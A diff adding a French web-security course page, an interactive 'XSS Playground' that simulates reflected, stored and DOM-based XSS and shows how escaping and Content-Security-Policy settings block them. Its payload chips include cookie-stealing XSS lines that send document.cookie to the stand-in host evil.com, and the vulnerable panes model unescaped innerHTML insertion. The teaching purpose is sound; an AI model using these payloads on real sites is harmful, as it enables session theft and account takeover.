@@ -1,0 +1,370 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>XSS Playground | S03 XSS</title>
+  <link rel="stylesheet" href="../../shared.css">
+  <style>
+    body { background-image: radial-gradient(ellipse 70% 40% at 50% 0%, rgba(239,68,68,0.08), transparent 60%); }
+    .lab-wrap { max-width: 860px; margin: 0 auto; padding: 2rem 1.4rem 3rem; }
+    .lab-banner { background: rgba(239,68,68,0.06); border: 1px solid rgba(239,68,68,0.2); border-radius: 14px; padding: 1.5rem; margin-bottom: 2rem; display: flex; align-items: center; gap: 1.2rem; }
+    .playground-tabs { display: flex; gap: 0.3rem; margin-bottom: 1.2rem; flex-wrap: wrap; }
+    .tab-btn { padding: 0.4rem 0.9rem; border: 1px solid var(--border); border-radius: 6px; background: rgba(255,255,255,0.03); cursor: pointer; font-size: 0.78rem; font-weight: 600; color: var(--muted); transition: all 0.18s; }
+    .tab-btn.active { border-color: var(--sec); background: rgba(239,68,68,0.1); color: var(--sec); }
+    .tab-content { display: none; }
+    .tab-content.active { display: block; }
+    .output-frame {
+      background: #fff; border-radius: 8px; padding: 0.8rem 1rem; min-height: 60px;
+      font-size: 0.85rem; border: 2px solid var(--border); margin-top: 0.6rem;
+      color: #111; position: relative;
+    }
+    .output-frame.vuln { border-color: rgba(239,68,68,0.5); }
+    .output-frame.safe  { border-color: rgba(63,185,80,0.5); }
+    .frame-label { font-size: 0.65rem; font-weight: 700; text-transform: uppercase; letter-spacing: 1px; position: absolute; top: -10px; left: 10px; padding: 0 6px; border-radius: 4px; }
+    .frame-label.vuln { background: rgba(239,68,68,0.9); color: #fff; }
+    .frame-label.safe  { background: rgba(63,185,80,0.9); color: #fff; }
+    .input-row { display: flex; gap: 0.5rem; align-items: center; margin: 0.8rem 0; }
+    .xss-input { flex: 1; padding: 0.45rem 0.7rem; background: rgba(0,0,0,0.3); border: 1px solid var(--border); border-radius: 6px; color: var(--text); font-family: monospace; font-size: 0.82rem; outline: none; }
+    .xss-input:focus { border-color: var(--sec); }
+    .payload-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(260px, 1fr)); gap: 0.4rem; margin-bottom: 0.8rem; }
+    .payload-chip { padding: 0.35rem 0.6rem; background: rgba(239,68,68,0.07); border: 1px solid rgba(239,68,68,0.2); border-radius: 6px; font-size: 0.71rem; font-family: monospace; color: var(--muted); cursor: pointer; transition: all 0.15s; }
+    .payload-chip:hover { background: rgba(239,68,68,0.15); color: var(--sec); border-color: var(--sec); }
+    .alert-modal { display: none; position: fixed; top: 50%; left: 50%; transform: translate(-50%,-50%); background: #fff; color: #111; padding: 1.5rem 2rem; border-radius: 12px; box-shadow: 0 20px 60px rgba(0,0,0,0.5); z-index: 1000; text-align: center; min-width: 260px; }
+    .alert-modal.show { display: block; animation: popIn 0.25s ease; }
+    @keyframes popIn { from { transform: translate(-50%,-50%) scale(0.7); opacity: 0; } to { transform: translate(-50%,-50%) scale(1); opacity: 1; } }
+    .overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.5); z-index: 999; }
+    .overlay.show { display: block; }
+    .demo-log { background: rgba(0,0,0,0.3); border: 1px solid var(--border); border-radius: 6px; padding: 0.7rem; font-family: monospace; font-size: 0.75rem; color: var(--muted); margin-top: 0.6rem; min-height: 40px; max-height: 120px; overflow-y: auto; }
+    .log-entry { padding: 0.1rem 0; }
+    .log-entry.attack { color: var(--sec); }
+    .log-entry.safe { color: var(--green); }
+  </style>
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🛡️ Sécurité Web</span>
+  <span class="header-sub">S03 — XSS Playground</span>
+  <a class="back-link" href="../cours.html">← Cours S03</a>
+</header>
+
+<div class="overlay" id="overlay" onclick="closeAlert()"></div>
+<div class="alert-modal" id="alert-modal">
+  <div style="font-size:2rem;margin-bottom:0.5rem">⚠️</div>
+  <div style="font-weight:700;font-size:1rem;margin-bottom:0.4rem">XSS Simulé</div>
+  <div id="alert-msg" style="font-size:0.85rem;color:#555;margin-bottom:1rem"></div>
+  <button onclick="closeAlert()" style="padding:0.4rem 1.2rem;background:#ef4444;color:#fff;border:none;border-radius:6px;cursor:pointer;font-weight:600">OK</button>
+  <div style="font-size:0.68rem;color:#999;margin-top:0.5rem">Simulation pédagogique — aucun code réel n'est exécuté</div>
+</div>
+
+<div class="lab-wrap">
+  <div class="lab-banner">
+    <div style="font-size:2.5rem;flex-shrink:0">👾</div>
+    <div>
+      <h2 style="font-size:1.1rem;font-weight:700;color:var(--sec);margin-bottom:0.3rem">XSS Playground</h2>
+      <p style="font-size:0.83rem;color:var(--muted)">Simulez les 3 types de XSS. Comparez le rendu vulnérable vs sécurisé. Aucun code n'est vraiment exécuté — tout est simulé.</p>
+    </div>
+  </div>
+
+  <div class="playground-tabs">
+    <button class="tab-btn active" onclick="switchTab('reflected')">Reflected XSS</button>
+    <button class="tab-btn" onclick="switchTab('stored')">Stored XSS</button>
+    <button class="tab-btn" onclick="switchTab('dom')">DOM-based XSS</button>
+    <button class="tab-btn" onclick="switchTab('defense')">Défense CSP</button>
+  </div>
+
+  <!-- TAB: Reflected -->
+  <div class="tab-content active" id="tab-reflected">
+    <p style="font-size:0.85rem;color:var(--muted);margin-bottom:0.8rem">L'input est directement reflété dans la réponse HTML. Testez les payloads ci-dessous :</p>
+    <div style="font-size:0.75rem;font-weight:700;color:var(--muted);margin-bottom:0.4rem">Payloads rapides :</div>
+    <div class="payload-grid">
+      <div class="payload-chip" onclick="setInput('ref-input',this.textContent)">&lt;script&gt;alert('XSS')&lt;/script&gt;</div>
+      <div class="payload-chip" onclick="setInput('ref-input',this.textContent)">&lt;img src=x onerror=alert(1)&gt;</div>
+      <div class="payload-chip" onclick="setInput('ref-input',this.textContent)">&lt;svg onload=alert(document.cookie)&gt;</div>
+      <div class="payload-chip" onclick="setInput('ref-input',this.textContent)">&lt;a href=javascript:alert(1)&gt;click&lt;/a&gt;</div>
+    </div>
+    <div class="input-row">
+      <input class="xss-input" id="ref-input" placeholder="Entrez un payload ou un texte normal..." oninput="updateReflected()">
+    </div>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin-top:0.5rem">
+      <div>
+        <div style="font-size:0.72rem;color:var(--muted);margin-bottom:0.3rem">Code vulnérable :</div>
+        <div style="font-family:monospace;font-size:0.72rem;background:rgba(0,0,0,0.3);padding:0.5rem;border-radius:6px;color:var(--muted)"><span style="color:var(--sec)">res.send</span>(`Résultats pour <span style="color:#f87171">${"{"}input{"}"}</span>`)</div>
+        <div class="output-frame vuln" style="margin-top:0.8rem;position:relative">
+          <span class="frame-label vuln">VULNÉRABLE</span>
+          <div id="ref-vuln-output" style="padding-top:0.3rem">Entrez quelque chose...</div>
+        </div>
+      </div>
+      <div>
+        <div style="font-size:0.72rem;color:var(--muted);margin-bottom:0.3rem">Code sécurisé :</div>
+        <div style="font-family:monospace;font-size:0.72rem;background:rgba(0,0,0,0.3);padding:0.5rem;border-radius:6px;color:var(--muted)"><span style="color:var(--green)">res.send</span>(`Résultats pour <span style="color:#86efac">{"{"}<span style="color:#fff">htmlEscape</span>(input){"}"}</span>`)</div>
+        <div class="output-frame safe" style="margin-top:0.8rem;position:relative">
+          <span class="frame-label safe">SÉCURISÉ</span>
+          <div id="ref-safe-output" style="padding-top:0.3rem">Entrez quelque chose...</div>
+        </div>
+      </div>
+    </div>
+    <div class="demo-log" id="ref-log"><span style="color:var(--faint)">Log des événements...</span></div>
+  </div>
+
+  <!-- TAB: Stored -->
+  <div class="tab-content" id="tab-stored">
+    <p style="font-size:0.85rem;color:var(--muted);margin-bottom:0.8rem">Simulez un forum. Les commentaires sont stockés et affichés à tous les visiteurs.</p>
+    <div class="payload-grid">
+      <div class="payload-chip" onclick="setInput('stored-input',this.textContent)">&lt;script&gt;document.location='https://evil.com/steal?c='+document.cookie&lt;/script&gt;</div>
+      <div class="payload-chip" onclick="setInput('stored-input',this.textContent)">&lt;img src=x onerror="fetch('https://evil.com/'+btoa(document.cookie))"&gt;</div>
+      <div class="payload-chip" onclick="setInput('stored-input',this.textContent)">Commentaire légitime !</div>
+    </div>
+    <div class="input-row">
+      <input class="xss-input" id="stored-input" placeholder="Votre commentaire...">
+      <button class="btn btn-sec" onclick="addComment()">Poster</button>
+    </div>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin-top:0.8rem">
+      <div>
+        <div style="font-size:0.72rem;color:var(--muted);margin-bottom:0.4rem">Forum vulnérable (innerHTML) :</div>
+        <div id="stored-vuln-comments" style="background:rgba(0,0,0,0.2);border:2px solid rgba(239,68,68,0.3);border-radius:8px;padding:0.7rem;min-height:80px;font-size:0.8rem">
+          <span style="color:var(--faint);font-size:0.75rem">Aucun commentaire...</span>
+        </div>
+      </div>
+      <div>
+        <div style="font-size:0.72rem;color:var(--muted);margin-bottom:0.4rem">Forum sécurisé (htmlEscape) :</div>
+        <div id="stored-safe-comments" style="background:rgba(0,0,0,0.2);border:2px solid rgba(63,185,80,0.3);border-radius:8px;padding:0.7rem;min-height:80px;font-size:0.8rem">
+          <span style="color:var(--faint);font-size:0.75rem">Aucun commentaire...</span>
+        </div>
+      </div>
+    </div>
+    <div class="demo-log" id="stored-log"><span style="color:var(--faint)">Log des événements...</span></div>
+  </div>
+
+  <!-- TAB: DOM -->
+  <div class="tab-content" id="tab-dom">
+    <p style="font-size:0.85rem;color:var(--muted);margin-bottom:0.8rem">Le serveur envoie la page, mais le JS client lit <code>location.hash</code> et l'insère dans le DOM :</p>
+    <pre style="background:rgba(0,0,0,0.3);padding:0.8rem;border-radius:8px;font-size:0.78rem;margin-bottom:1rem"><code><span style="color:var(--sec)">// Vulnérable</span>
+<span style="color:#c9d1d9">const name = location.hash.slice(1);
+document.getElementById('greeting').<span style="color:#f87171">innerHTML</span> = 'Bonjour ' + name;</span>
+
+<span style="color:var(--green)">// Sécurisé</span>
+<span style="color:#c9d1d9">document.getElementById('greeting').<span style="color:#86efac">textContent</span> = 'Bonjour ' + name;</span></code></pre>
+    <div class="payload-grid">
+      <div class="payload-chip" onclick="setDomHash(this.textContent)">&lt;img src=x onerror=alert(1)&gt;</div>
+      <div class="payload-chip" onclick="setDomHash(this.textContent)">&lt;svg/onload=alert('cookie:'+document.cookie)&gt;</div>
+      <div class="payload-chip" onclick="setDomHash('Alice')">Alice (input normal)</div>
+    </div>
+    <div class="input-row">
+      <span style="font-size:0.8rem;color:var(--muted);font-family:monospace">location.hash = #</span>
+      <input class="xss-input" id="dom-input" placeholder="payload ou nom..." oninput="updateDom()">
+    </div>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin-top:0.5rem">
+      <div class="output-frame vuln" style="position:relative">
+        <span class="frame-label vuln">innerHTML — VULNÉRABLE</span>
+        <div id="dom-vuln" style="padding-top:0.5rem;font-size:0.85rem;color:#111">Bonjour ...</div>
+      </div>
+      <div class="output-frame safe" style="position:relative">
+        <span class="frame-label safe">textContent — SÉCURISÉ</span>
+        <div id="dom-safe" style="padding-top:0.5rem;font-size:0.85rem;color:#111">Bonjour ...</div>
+      </div>
+    </div>
+    <div class="demo-log" id="dom-log"><span style="color:var(--faint)">Log des événements...</span></div>
+  </div>
+
+  <!-- TAB: Defense -->
+  <div class="tab-content" id="tab-defense">
+    <p style="font-size:0.85rem;color:var(--muted);margin-bottom:1rem">Configurez une CSP et voyez quels scripts sont bloqués ou autorisés :</p>
+    <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:0.8rem;margin-bottom:1.2rem">
+      <div class="card" style="cursor:pointer;gap:0.3rem" onclick="testCsp('none')">
+        <div style="font-weight:700;font-size:0.85rem">Sans CSP</div>
+        <div style="font-size:0.75rem;color:var(--muted)">Aucune restriction — tout script s'exécute</div>
+        <span class="tag" style="background:rgba(239,68,68,0.15);color:var(--sec)">Dangereux</span>
+      </div>
+      <div class="card" style="cursor:pointer;gap:0.3rem" onclick="testCsp('self')">
+        <div style="font-weight:700;font-size:0.85rem">script-src 'self'</div>
+        <div style="font-size:0.75rem;color:var(--muted)">Scripts du même domaine uniquement</div>
+        <span class="tag" style="background:rgba(251,191,36,0.15);color:var(--yellow)">Moyen</span>
+      </div>
+      <div class="card" style="cursor:pointer;gap:0.3rem" onclick="testCsp('nonce')">
+        <div style="font-weight:700;font-size:0.85rem">script-src 'nonce-ABC'</div>
+        <div style="font-size:0.75rem;color:var(--muted)">Seuls les scripts avec nonce valide</div>
+        <span class="tag tag-green">Recommandé</span>
+      </div>
+      <div class="card" style="cursor:pointer;gap:0.3rem" onclick="testCsp('strict')">
+        <div style="font-weight:700;font-size:0.85rem">CSP Stricte</div>
+        <div style="font-size:0.75rem;color:var(--muted)">Nonce + object-src 'none' + base-uri 'self'</div>
+        <span class="tag tag-green">Optimal</span>
+      </div>
+    </div>
+    <div id="csp-result" style="background:rgba(0,0,0,0.3);border:1px solid var(--border);border-radius:8px;padding:1rem;font-size:0.82rem;min-height:80px">
+      <span style="color:var(--faint)">Cliquez sur une configuration pour voir l'effet...</span>
+    </div>
+    <div class="demo-log" id="csp-log"><span style="color:var(--faint)">Log des événements...</span></div>
+  </div>
+</div>
+
+<script src="../../shared.js" defer></script>
+<script>
+function htmlEscape(s) {
+  return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#39;');
+}
+
+function isXSS(input) {
+  return /<[^>]+>/.test(input) || /javascript:/i.test(input) || /on\w+\s*=/i.test(input);
+}
+
+function addLog(logId, msg, type) {
+  const log = document.getElementById(logId);
+  if (log.querySelector('.faint-msg')) log.innerHTML = '';
+  const d = document.createElement('div');
+  d.className = 'log-entry ' + (type || '');
+  d.textContent = '[' + new Date().toLocaleTimeString() + '] ' + msg;
+  log.prepend(d);
+}
+
+function showAlert(msg) {
+  document.getElementById('alert-msg').textContent = msg;
+  document.getElementById('alert-modal').classList.add('show');
+  document.getElementById('overlay').classList.add('show');
+}
+function closeAlert() {
+  document.getElementById('alert-modal').classList.remove('show');
+  document.getElementById('overlay').classList.remove('show');
+}
+
+function switchTab(name) {
+  document.querySelectorAll('.tab-btn').forEach((b,i) => {
+    const names = ['reflected','stored','dom','defense'];
+    b.classList.toggle('active', names[i] === name);
+  });
+  document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+  document.getElementById('tab-' + name).classList.add('active');
+}
+
+function setInput(id, val) {
+  document.getElementById(id).value = val;
+  document.getElementById(id).dispatchEvent(new Event('input'));
+}
+
+function setDomHash(val) {
+  document.getElementById('dom-input').value = val;
+  updateDom();
+}
+
+// Reflected
+function updateReflected() {
+  const input = document.getElementById('ref-input').value;
+  const vuln = document.getElementById('ref-vuln-output');
+  const safe = document.getElementById('ref-safe-output');
+
+  if (isXSS(input)) {
+    vuln.innerHTML = '<div style="color:#ef4444;font-size:0.75rem;font-weight:700">⚠️ XSS DÉTECTÉ — Simulation d\'exécution :</div><div style="color:#f87171;font-size:0.78rem;font-family:monospace">' + htmlEscape(input) + '</div>';
+    addLog('ref-log', 'XSS détecté dans l\'input : ' + input.substring(0,40), 'attack');
+    showAlert('Payload XSS :\n' + input.substring(0,80) + '\n\nEn production, ce code s\'exécuterait dans le navigateur de la victime.');
+  } else {
+    vuln.textContent = 'Résultats pour : ' + input;
+  }
+  safe.textContent = 'Résultats pour : ' + input;
+  if (!isXSS(input) && input) addLog('ref-log', 'Input sûr affiché : ' + input.substring(0,30), 'safe');
+}
+
+// Stored
+let comments = [];
+function addComment() {
+  const input = document.getElementById('stored-input').value.trim();
+  if (!input) return;
+  comments.push(input);
+  renderComments();
+  document.getElementById('stored-input').value = '';
+}
+
+function renderComments() {
+  const vuln = document.getElementById('stored-vuln-comments');
+  const safe = document.getElementById('stored-safe-comments');
+  if (!comments.length) { vuln.innerHTML = safe.innerHTML = '<span style="color:var(--faint);font-size:0.75rem">Aucun commentaire...</span>'; return; }
+
+  let vulnHtml = '', safeHtml = '';
+  comments.forEach((c, i) => {
+    const isAttack = isXSS(c);
+    if (isAttack) addLog('stored-log', 'Commentaire XSS stocké #' + (i+1) + ' — affiché chez tous les visiteurs !', 'attack');
+    else addLog('stored-log', 'Commentaire légitime posté.', 'safe');
+
+    if (isAttack) {
+      vulnHtml += `<div style="padding:0.3rem 0;border-bottom:1px solid rgba(239,68,68,0.2);font-size:0.78rem">
+        <span style="color:#ef4444;font-weight:700">🚨 XSS EXÉCUTÉ</span><br>
+        <span style="font-family:monospace;font-size:0.72rem;color:#f87171">${htmlEscape(c)}</span>
+      </div>`;
+      setTimeout(() => showAlert('Stored XSS détecté !\nCe payload serait exécuté chez TOUS les visiteurs du forum.'), 200);
+    } else {
+      vulnHtml += `<div style="padding:0.3rem 0;border-bottom:1px solid rgba(255,255,255,0.05);font-size:0.78rem;color:#333">${c}</div>`;
+    }
+    safeHtml += `<div style="padding:0.3rem 0;border-bottom:1px solid rgba(255,255,255,0.05);font-size:0.78rem;color:#333">${htmlEscape(c)}</div>`;
+  });
+  vuln.innerHTML = vulnHtml;
+  safe.innerHTML = safeHtml;
+}
+
+// DOM
+function updateDom() {
+  const input = document.getElementById('dom-input').value;
+  const vulnEl = document.getElementById('dom-vuln');
+  const safeEl = document.getElementById('dom-safe');
+
+  if (isXSS(input)) {
+    vulnEl.innerHTML = '<span style="color:#ef4444;font-size:0.75rem;font-weight:700">⚠️ XSS via innerHTML :</span><br><code style="font-size:0.7rem;color:#f87171">' + htmlEscape(input) + '</code>';
+    addLog('dom-log', 'DOM XSS via innerHTML : ' + input.substring(0,50), 'attack');
+    setTimeout(() => showAlert('DOM XSS via innerHTML !\nlocation.hash = #' + input + '\n\nLe texte est interprété comme HTML.'), 200);
+  } else {
+    vulnEl.textContent = 'Bonjour ' + (input || '...');
+  }
+  safeEl.textContent = 'Bonjour ' + (input || '...');
+  if (!isXSS(input) && input) addLog('dom-log', 'Input sûr : textContent affiche le texte brut.', 'safe');
+}
+
+// CSP
+function testCsp(level) {
+  const scenarios = [
+    { tag: '&lt;script&gt;alert(1)&lt;/script&gt; (inline)', external: false, inline: true },
+    { tag: '&lt;script src="https://evil.com/xss.js"&gt; (externe)', external: true, inline: false },
+    { tag: 'Script &lt;script nonce="ABC"&gt; (avec nonce)', nonce: 'ABC', inline: true },
+    { tag: 'Script &lt;script nonce="WRONG"&gt; (mauvais nonce)', nonce: 'WRONG', inline: true },
+  ];
+
+  const results = {
+    none: { inline: true, external: true, nonce_correct: true, nonce_wrong: true, label: 'Sans CSP — tout est autorisé', color: 'var(--sec)' },
+    self: { inline: false, external: false, nonce_correct: false, nonce_wrong: false, label: "script-src 'self' — scripts du même domaine uniquement", color: 'var(--yellow)' },
+    nonce: { inline: false, external: false, nonce_correct: true, nonce_wrong: false, label: "script-src 'nonce-ABC' — seuls les scripts avec nonce=ABC", color: 'var(--green)' },
+    strict: { inline: false, external: false, nonce_correct: true, nonce_wrong: false, label: "CSP Stricte — nonce + object-src 'none' + base-uri 'self'", color: 'var(--green)' },
+  };
+
+  const r = results[level];
+  const cspHeaders = {
+    none: "(Aucun en-tête CSP)",
+    self: "Content-Security-Policy: script-src 'self'",
+    nonce: "Content-Security-Policy: script-src 'nonce-ABC'",
+    strict: "Content-Security-Policy: script-src 'nonce-ABC'; object-src 'none'; base-uri 'self'"
+  };
+
+  let html = `<div style="font-weight:700;color:${r.color};margin-bottom:0.6rem">${r.label}</div>
+    <div style="font-family:monospace;font-size:0.72rem;color:var(--muted);background:rgba(0,0,0,0.3);padding:0.4rem 0.7rem;border-radius:6px;margin-bottom:0.8rem">${cspHeaders[level]}</div>
+    <div style="font-size:0.78rem">`;
+
+  const tests = [
+    { label: 'Script inline &lt;script&gt;', allowed: r.inline },
+    { label: 'Script externe evil.com', allowed: r.external },
+    { label: 'Script nonce="ABC" (correct)', allowed: r.nonce_correct },
+    { label: 'Script nonce="WRONG" (incorrect)', allowed: r.nonce_wrong },
+  ];
+
+  tests.forEach(t => {
+    const icon = t.allowed ? '🔴 AUTORISÉ' : '🟢 BLOQUÉ';
+    const col = t.allowed ? '#f87171' : '#86efac';
+    html += `<div style="display:flex;justify-content:space-between;padding:0.2rem 0;border-bottom:1px solid rgba(255,255,255,0.05)"><span style="color:var(--muted)">${t.label}</span><span style="font-weight:700;color:${col}">${icon}</span></div>`;
+  });
+
+  html += '</div>';
+  document.getElementById('csp-result').innerHTML = html;
+  addLog('csp-log', 'Configuration testée : ' + r.label, r.inline ? 'attack' : 'safe');
+}
+</script>
+</body>
+</html>
